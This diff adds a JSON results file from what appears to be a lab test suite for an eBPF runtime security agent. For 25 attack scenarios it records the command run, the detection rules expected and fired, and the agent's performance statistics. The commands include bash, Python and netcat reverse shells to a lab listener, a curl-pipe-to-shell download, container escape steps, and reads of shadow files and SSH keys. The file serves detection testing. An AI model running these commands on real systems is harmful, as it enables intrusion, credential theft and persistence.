@@ -1,0 +1,852 @@
+{
+  "summary": {
+    "suite": "scenarios",
+    "cases": 25,
+    "detected": 25,
+    "detection_rate": 1.0,
+    "kernel_drops": 0,
+    "agent_cpu_percent": 1.536151064198036
+  },
+  "cases": [
+    {
+      "id": "S01",
+      "name": "Web command injection runs recon commands",
+      "category": "web shell",
+      "mitre": [
+        "T1190",
+        "T1505.003"
+      ],
+      "run": "curl -s 'http://127.0.0.1:8080/?host=127.0.0.1;id;uname%20-a' >/dev/null",
+      "expect": [
+        "NJ-WEB-001",
+        "NJ-WEB-002"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700317.8061092,
+      "t1": 1797700317.8341627,
+      "t2": 1797700319.8345,
+      "fired": [
+        "NJ-WEB-001",
+        "NJ-WEB-002"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1059.004",
+        "T1082",
+        "T1105",
+        "T1505.003"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S02",
+      "name": "Web command injection opens a bash /dev/tcp reverse shell",
+      "category": "reverse shell",
+      "mitre": [
+        "T1190",
+        "T1059.004"
+      ],
+      "run": "curl -s --max-time 8 'http://127.0.0.1:8080/?host=127.0.0.1;bash%20-c%20%22bash%20-i%20%3E%26%20/dev/tcp/listener/4444%200%3E%261%22' >/dev/null",
+      "expect": [
+        "NJ-RSH-001",
+        "NJ-RSH-004",
+        "NJ-RSH-007"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700319.8346276,
+      "t1": 1797700319.8647857,
+      "t2": 1797700321.8649292,
+      "fired": [
+        "NJ-RSH-001",
+        "NJ-RSH-003",
+        "NJ-RSH-004",
+        "NJ-RSH-007",
+        "NJ-WEB-001"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1059",
+        "T1059.004",
+        "T1071",
+        "T1095",
+        "T1505.003"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S03",
+      "name": "Python reverse shell (socket dup2 onto stdio, then /bin/sh)",
+      "category": "reverse shell",
+      "mitre": [
+        "T1059.006",
+        "T1059.004"
+      ],
+      "run": "docker exec nj-victim timeout 8 python3 -c 'import socket,os,subprocess;s=socket.create_connection((\"listener\",4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call([\"/bin/sh\",\"-i\"])'",
+      "expect": [
+        "NJ-RSH-004",
+        "NJ-RSH-001",
+        "NJ-RSH-003"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700321.865058,
+      "t1": 1797700322.053204,
+      "t2": 1797700324.0532937,
+      "fired": [
+        "NJ-MIN-002",
+        "NJ-RSH-001",
+        "NJ-RSH-003",
+        "NJ-RSH-004"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1059",
+        "T1059.004",
+        "T1071",
+        "T1095",
+        "T1496",
+        "T1571"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S04",
+      "name": "mkfifo + netcat pipeline shell",
+      "category": "reverse shell",
+      "mitre": [
+        "T1059.004",
+        "T1095"
+      ],
+      "run": "docker exec nj-victim timeout 6 sh -c 'rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc listener 4444 >/tmp/f'",
+      "expect": [
+        "NJ-RSH-006"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700324.053368,
+      "t1": 1797700324.1703858,
+      "t2": 1797700326.1706533,
+      "fired": [
+        "NJ-RSH-006"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1059.004",
+        "T1095"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S05",
+      "name": "Shell piped from a download (curl | sh)",
+      "category": "execution",
+      "mitre": [
+        "T1105",
+        "T1059.004"
+      ],
+      "run": "docker exec nj-victim sh -c 'curl -s http://listener:8000/run.sh | sh'",
+      "expect": [
+        "NJ-EXE-003"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700326.170812,
+      "t1": 1797700326.3270574,
+      "t2": 1797700328.327313,
+      "fired": [
+        "NJ-EXE-003"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1059.004",
+        "T1105"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S06",
+      "name": "Filesystem mount from a container with CAP_SYS_ADMIN",
+      "category": "container escape",
+      "mitre": [
+        "T1611"
+      ],
+      "run": "docker run --rm --cap-add SYS_ADMIN --security-opt seccomp=unconfined --security-opt apparmor=unconfined nightjar-lab-victim sh -c 'mount -t tmpfs none /mnt && umount /mnt'",
+      "expect": [
+        "NJ-ESC-001"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700328.3274348,
+      "t1": 1797700328.8981388,
+      "t2": 1797700330.8982532,
+      "fired": [
+        "NJ-ESC-001"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1611"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S07",
+      "name": "Mount then chroot inside a container",
+      "category": "container escape",
+      "mitre": [
+        "T1611"
+      ],
+      "run": "docker run --rm --cap-add SYS_ADMIN --security-opt seccomp=unconfined --security-opt apparmor=unconfined nightjar-lab-victim sh -c 'mount -t tmpfs none /mnt && chroot / true; umount /mnt'",
+      "expect": [
+        "NJ-ESC-021",
+        "NJ-ESC-010"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700330.8983424,
+      "t1": 1797700331.4344864,
+      "t2": 1797700333.4346464,
+      "fired": [
+        "NJ-ESC-001",
+        "NJ-ESC-010",
+        "NJ-ESC-011",
+        "NJ-ESC-021"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1611"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S08",
+      "name": "Namespace change inside a container (unshare, nsenter)",
+      "category": "container escape",
+      "mitre": [
+        "T1611"
+      ],
+      "run": "docker run --rm --cap-add SYS_ADMIN --security-opt seccomp=unconfined --security-opt apparmor=unconfined nightjar-lab-victim sh -c 'unshare --mount true; nsenter --target 1 --uts true'",
+      "expect": [
+        "NJ-ESC-007",
+        "NJ-ESC-011"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700333.4347525,
+      "t1": 1797700333.9622278,
+      "t2": 1797700335.9623604,
+      "fired": [
+        "NJ-ESC-001",
+        "NJ-ESC-007",
+        "NJ-ESC-011"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1611"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S09",
+      "name": "Host file read through /proc/1/root from a host-PID container",
+      "category": "container escape",
+      "mitre": [
+        "T1611"
+      ],
+      "run": "docker run --rm --pid=host --cap-add SYS_PTRACE nightjar-lab-victim cat /proc/1/root/etc/hostname >/dev/null",
+      "expect": [
+        "NJ-ESC-002"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700335.9624412,
+      "t1": 1797700336.4699318,
+      "t2": 1797700338.4701388,
+      "fired": [
+        "NJ-ESC-002"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1611"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S10",
+      "name": "Docker API socket used from inside a container",
+      "category": "container escape",
+      "mitre": [
+        "T1611",
+        "T1610"
+      ],
+      "run": "docker run --rm -v /var/run/docker.sock:/var/run/docker.sock nightjar-lab-victim curl -s --unix-socket /var/run/docker.sock http://localhost/version >/dev/null",
+      "expect": [
+        "NJ-ESC-006"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700338.4702594,
+      "t1": 1797700339.0340035,
+      "t2": 1797700341.0350769,
+      "fired": [
+        "NJ-ESC-006"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1610",
+        "T1611"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S11",
+      "name": "cgroup v1 release_agent written from a privileged container",
+      "category": "container escape",
+      "mitre": [
+        "T1611"
+      ],
+      "run": "docker run --rm --privileged nightjar-lab-victim sh -c 'mkdir -p /tmp/cg && mount -t cgroup -o none,name=lab cgroup /tmp/cg && cat /tmp/cg/release_agent > /tmp/cg/release_agent; umount /tmp/cg'",
+      "expect": [
+        "NJ-ESC-003",
+        "NJ-ESC-001"
+      ],
+      "exit_code": 32,
+      "stderr_tail": "mount: /tmp/cg: permission denied.\n       dmesg(1) may have more information after failed mount system call.\numount: /tmp/cg: not mounted.\n",
+      "t0": 1797700341.0352724,
+      "t1": 1797700341.5441012,
+      "t2": 1797700343.544349,
+      "fired": [
+        "NJ-ESC-001"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1611"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S12",
+      "name": "Kernel module load attempted from a container",
+      "category": "container escape",
+      "mitre": [
+        "T1547.006",
+        "T1611"
+      ],
+      "run": "docker run --rm --cap-add SYS_MODULE --security-opt seccomp=unconfined nightjar-lab-victim python3 -c 'import ctypes; ctypes.CDLL(None).syscall(313, -1, b\"\", 0)'",
+      "expect": [
+        "NJ-ESC-008"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700343.544498,
+      "t1": 1797700344.1317728,
+      "t2": 1797700346.1318426,
+      "fired": [
+        "NJ-ESC-008"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1547.006",
+        "T1611"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S13",
+      "name": "Renamed miner dropped in /tmp, connects to pool, burns CPU",
+      "category": "crypto-mining",
+      "mitre": [
+        "T1496"
+      ],
+      "run": "docker exec nj-victim sh -c 'cp /opt/sim/fake_miner.py /tmp/kworkerd && chmod +x /tmp/kworkerd && /tmp/kworkerd listener 3333 30'",
+      "settle": 8,
+      "expect": [
+        "NJ-MIN-003",
+        "NJ-MIN-004",
+        "NJ-MIN-002"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700346.1319888,
+      "t1": 1797700376.3093483,
+      "t2": 1797700384.3095844,
+      "fired": [
+        "NJ-EXE-001",
+        "NJ-MIN-002",
+        "NJ-MIN-003",
+        "NJ-MIN-004",
+        "NJ-MIN-005"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1105",
+        "T1204.002",
+        "T1496",
+        "T1571"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S14",
+      "name": "Miner launched with pool URL and miner flags",
+      "category": "crypto-mining",
+      "mitre": [
+        "T1496"
+      ],
+      "run": "docker exec nj-victim python3 /opt/sim/fake_miner.py listener 3333 2 -o stratum+tcp://listener:3333 --donate-level 1",
+      "expect": [
+        "NJ-MIN-001"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700384.3097634,
+      "t1": 1797700386.4339254,
+      "t2": 1797700388.4340475,
+      "fired": [
+        "NJ-MIN-001",
+        "NJ-MIN-002"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1496",
+        "T1571"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S15",
+      "name": "ptrace attach and memory write to another process",
+      "category": "process injection",
+      "mitre": [
+        "T1055.008"
+      ],
+      "run": "docker exec nj-victim python3 /opt/sim/ptrace_probe.py",
+      "expect": [
+        "NJ-PTR-010",
+        "NJ-PTR-002",
+        "NJ-PTR-001"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700388.4341173,
+      "t1": 1797700388.5458724,
+      "t2": 1797700390.547648,
+      "fired": [
+        "NJ-PTR-001",
+        "NJ-PTR-002",
+        "NJ-PTR-010"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1055",
+        "T1055.008"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S16",
+      "name": "Another process's memory read via /proc/<pid>/mem",
+      "category": "process injection",
+      "mitre": [
+        "T1055.009"
+      ],
+      "run": "docker exec nj-victim python3 /opt/sim/ptrace_probe.py --mem",
+      "expect": [
+        "NJ-PTR-003"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700390.5478172,
+      "t1": 1797700390.6486645,
+      "t2": 1797700392.6503813,
+      "fired": [
+        "NJ-PTR-001",
+        "NJ-PTR-002",
+        "NJ-PTR-003",
+        "NJ-PTR-010"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1003",
+        "T1055",
+        "T1055.008",
+        "T1055.009"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S17",
+      "name": "Program executed from an anonymous memfd",
+      "category": "defense evasion",
+      "mitre": [
+        "T1620"
+      ],
+      "run": "docker exec nj-victim python3 /opt/sim/memfd_exec.py",
+      "expect": [
+        "NJ-EXE-002"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700392.6504738,
+      "t1": 1797700392.754226,
+      "t2": 1797700394.7606058,
+      "fired": [
+        "NJ-EXE-002"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1027",
+        "T1620"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S18",
+      "name": "/etc/shadow read in a container",
+      "category": "credential access",
+      "mitre": [
+        "T1003.008"
+      ],
+      "run": "docker exec nj-victim cat /etc/shadow >/dev/null",
+      "expect": [
+        "NJ-CRD-001"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700394.760704,
+      "t1": 1797700394.8899493,
+      "t2": 1797700396.8904362,
+      "fired": [
+        "NJ-CRD-001"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1003.008"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S19",
+      "name": "SSH private key copied",
+      "category": "credential access",
+      "mitre": [
+        "T1552.004"
+      ],
+      "run": "docker exec nj-victim cp /root/.ssh/id_ed25519 /tmp/k && docker exec nj-victim rm -f /tmp/k",
+      "expect": [
+        "NJ-CRD-002"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700396.8905227,
+      "t1": 1797700397.1101127,
+      "t2": 1797700399.11151,
+      "fired": [
+        "NJ-CRD-002"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1552.004"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S20",
+      "name": "Key appended to authorized_keys",
+      "category": "persistence",
+      "mitre": [
+        "T1098.004"
+      ],
+      "run": "docker exec nj-victim sh -c 'cat /root/.ssh/id_ed25519.pub >> /root/.ssh/authorized_keys'",
+      "expect": [
+        "NJ-PER-001"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700399.111598,
+      "t1": 1797700399.2604933,
+      "t2": 1797700401.260678,
+      "fired": [
+        "NJ-PER-001"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1098.004"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S21",
+      "name": "Cron job dropped in /etc/cron.d",
+      "category": "persistence",
+      "mitre": [
+        "T1053.003"
+      ],
+      "run": "docker exec nj-victim sh -c 'echo \"* * * * * root true\" > /etc/cron.d/lab && rm /etc/cron.d/lab'",
+      "expect": [
+        "NJ-PER-002"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700401.261071,
+      "t1": 1797700401.380629,
+      "t2": 1797700403.3809793,
+      "fired": [
+        "NJ-PER-002"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1053.003"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S22",
+      "name": "/etc/ld.so.preload written",
+      "category": "persistence",
+      "mitre": [
+        "T1574.006"
+      ],
+      "run": "docker exec nj-victim sh -c ': > /etc/ld.so.preload && rm /etc/ld.so.preload'",
+      "expect": [
+        "NJ-PER-004"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700403.3810985,
+      "t1": 1797700403.4750555,
+      "t2": 1797700405.475267,
+      "fired": [
+        "NJ-PER-004"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1574.006"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S23",
+      "name": "Local account created",
+      "category": "persistence",
+      "mitre": [
+        "T1136.001"
+      ],
+      "run": "docker exec nj-victim sh -c 'useradd -M labuser && userdel labuser'",
+      "expect": [
+        "NJ-PER-006"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700405.47536,
+      "t1": 1797700405.6644347,
+      "t2": 1797700407.6649628,
+      "fired": [
+        "NJ-PER-006"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1098",
+        "T1136.001"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S24",
+      "name": "Shell history wiped",
+      "category": "defense evasion",
+      "mitre": [
+        "T1070.003"
+      ],
+      "run": "docker exec nj-victim sh -c 'cat /dev/null > /root/.bash_history'",
+      "expect": [
+        "NJ-EVA-001"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700407.6650603,
+      "t1": 1797700407.7493832,
+      "t2": 1797700409.7495728,
+      "fired": [
+        "NJ-EVA-001"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1070.003"
+      ],
+      "technique_match": false
+    },
+    {
+      "id": "S25",
+      "name": "SUID bit set on a copied binary",
+      "category": "privilege escalation",
+      "mitre": [
+        "T1548.001"
+      ],
+      "run": "docker exec nj-victim sh -c 'cp /bin/true /tmp/t && chmod u+s /tmp/t && rm /tmp/t'",
+      "expect": [
+        "NJ-EXE-004"
+      ],
+      "exit_code": 0,
+      "stderr_tail": "",
+      "t0": 1797700409.74966,
+      "t1": 1797700409.8377452,
+      "t2": 1797700411.8379934,
+      "fired": [
+        "NJ-EXE-004"
+      ],
+      "detected_expected": true,
+      "any_alert": true,
+      "mitre_fired": [
+        "T1548.001"
+      ],
+      "technique_match": false
+    }
+  ],
+  "agent_stats": {
+    "started": "2026-12-19T17:11:56.796276807Z",
+    "seconds": 95.042735967,
+    "events": {
+      "connect": 82,
+      "cpu": 1,
+      "dup": 6,
+      "exec": 258,
+      "exit": 444,
+      "fork": 343,
+      "open": 95,
+      "ptrace": 4,
+      "syscall": 669
+    },
+    "events_total": 1902,
+    "kernel_emitted": {
+      "connect": 82,
+      "dup": 6,
+      "exec": 258,
+      "exit": 444,
+      "fork": 343,
+      "open": 95,
+      "ptrace": 4,
+      "syscall": 669
+    },
+    "kernel_dropped": 0,
+    "rule_evaluations": 16725,
+    "rule_eval_errors": 0,
+    "alerts": {
+      "NJ-CRD-001": 1,
+      "NJ-CRD-002": 1,
+      "NJ-ESC-001": 4,
+      "NJ-ESC-002": 1,
+      "NJ-ESC-006": 1,
+      "NJ-ESC-007": 2,
+      "NJ-ESC-008": 1,
+      "NJ-ESC-010": 1,
+      "NJ-ESC-011": 3,
+      "NJ-ESC-021": 1,
+      "NJ-EVA-001": 1,
+      "NJ-EXE-001": 1,
+      "NJ-EXE-002": 1,
+      "NJ-EXE-003": 1,
+      "NJ-EXE-004": 1,
+      "NJ-MIN-001": 1,
+      "NJ-MIN-002": 3,
+      "NJ-MIN-003": 1,
+      "NJ-MIN-004": 1,
+      "NJ-MIN-005": 1,
+      "NJ-PER-001": 1,
+      "NJ-PER-002": 1,
+      "NJ-PER-004": 1,
+      "NJ-PER-006": 2,
+      "NJ-PTR-001": 2,
+      "NJ-PTR-002": 2,
+      "NJ-PTR-003": 1,
+      "NJ-PTR-010": 2,
+      "NJ-RSH-001": 2,
+      "NJ-RSH-003": 2,
+      "NJ-RSH-004": 2,
+      "NJ-RSH-006": 1,
+      "NJ-RSH-007": 4,
+      "NJ-WEB-001": 4,
+      "NJ-WEB-002": 2
+    },
+    "suppressed": {
+      "NJ-CRD-001": 1,
+      "NJ-CRD-002": 1,
+      "NJ-EXE-003": 1,
+      "NJ-PER-001": 1,
+      "NJ-PER-002": 1,
+      "NJ-PER-004": 1,
+      "NJ-PER-006": 70,
+      "NJ-RSH-003": 4
+    },
+    "proc_table": 143,
+    "agent_cpu_seconds": 1.46,
+    "agent_cpu_percent_of_one_core": 1.536151064198036,
+    "agent_rss_mb": 51.65625,
+    "probes": [
+      "sched_process_exec",
+      "sched_process_fork",
+      "sched_process_exit",
+      "sys_enter_execve",
+      "sys_enter_execveat",
+      "security_file_open",
+      "sys_enter_connect",
+      "sys_exit_connect",
+      "sys_enter_dup2",
+      "sys_enter_dup3",
+      "sys_enter_ptrace",
+      "sys_enter_process_vm_writev",
+      "sys_enter_rename",
+      "sys_enter_renameat",
+      "sys_enter_renameat2",
+      "sys_enter_mount",
+      "sys_enter_fsopen",
+      "sys_enter_move_mount",
+      "sys_enter_setns",
+      "sys_enter_unshare",
+      "sys_enter_init_module",
+      "sys_enter_finit_module",
+      "sys_enter_memfd_create",
+      "sys_enter_socket",
+      "sys_enter_bpf",
+      "sys_enter_open_by_handle_at",
+      "sys_enter_pivot_root",
+      "sys_enter_chroot"
+    ],
+    "bpf_prog_ids": {
+      "enter_connect": 2572,
+      "enter_dup2": 2573,
+      "enter_dup3": 2574,
+      "enter_execve": 2575,
+      "exit_connect": 2593,
+      "handle_exec": 2594,
+      "handle_exit": 2595,
+      "handle_fork": 2596,
+      "on_file_open": 2597
+    }
+  }
+}
